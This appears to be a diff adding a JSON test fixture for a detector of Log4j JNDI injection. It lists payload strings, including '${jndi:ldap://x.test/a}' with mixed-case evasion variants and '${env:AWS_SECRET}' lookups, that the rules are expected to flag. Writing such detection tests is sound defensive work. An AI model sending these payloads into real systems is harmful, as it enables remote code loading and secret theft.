@@ -1,0 +1,43 @@
+{
+ "class": "jndi",
+ "fires": {
+  "jndi.jndi_scheme": [
+   [
+    "q",
+    "${Jndi:lDaP://X.tESt/A}"
+   ],
+   [
+    "q",
+    "${jndi:ldap://x.test/a}"
+   ]
+  ],
+  "jndi.jndi_bare": [
+   [
+    "q",
+    "${Jndi:lDaP://X.tESt/A}"
+   ],
+   [
+    "q",
+    "${jndi:ldap://x.test/a}"
+   ]
+  ],
+  "jndi.log4j_lookup": [
+   [
+    "q",
+    "${ENV:AWS_SECRET}"
+   ],
+   [
+    "q",
+    "${env:AWS_SECRET}\\xe9"
+   ]
+  ]
+ },
+ "detect": [
+  [
+   "q",
+   "${jndi:ldap://x.test/a}",
+   "jndi"
+  ]
+ ],
+ "benign": []
+}
